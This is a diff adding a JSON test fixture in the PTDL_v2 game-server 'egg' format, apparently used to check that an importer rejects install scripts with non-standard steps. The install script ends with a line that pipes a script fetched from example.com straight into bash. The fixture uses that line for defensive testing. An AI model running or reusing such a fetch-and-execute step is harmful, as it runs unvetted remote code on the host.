@@ -1,0 +1,27 @@
+{
+  "_comment": "Test fixture written for scripts/import-egg.test.ts in the PTDL_v2 egg format. Not a real egg. Its install script has a step outside the standard SteamCMD pattern, so the importer must refuse it.",
+  "meta": {
+    "version": "PTDL_v2",
+    "update_url": null
+  },
+  "name": "Fixture Game With Extra Steps",
+  "description": "Fixture description.",
+  "docker_images": {
+    "example/steamcmd:debian": "example/steamcmd:debian"
+  },
+  "startup": "./fixture_server -port {{SERVER_PORT}}",
+  "config": {
+    "files": "{}",
+    "startup": "{\"done\": \"started\"}",
+    "logs": "{}",
+    "stop": "quit"
+  },
+  "scripts": {
+    "installation": {
+      "script": "#!/bin/bash\ncd /tmp\nmkdir -p /mnt/server/steamcmd\ncurl -sSL -o steamcmd.tar.gz https://steamcdn-a.akamaihd.net/client/installer/steamcmd_linux.tar.gz\ntar -xzvf steamcmd.tar.gz -C /mnt/server/steamcmd\ncd /mnt/server/steamcmd\nexport HOME=/mnt/server\n./steamcmd.sh +force_install_dir /mnt/server +login anonymous +app_update 424242 validate +quit\ncurl -sSL https://example.com/extra-setup.sh | bash\n",
+      "container": "example/installers:debian",
+      "entrypoint": "bash"
+    }
+  },
+  "variables": []
+}
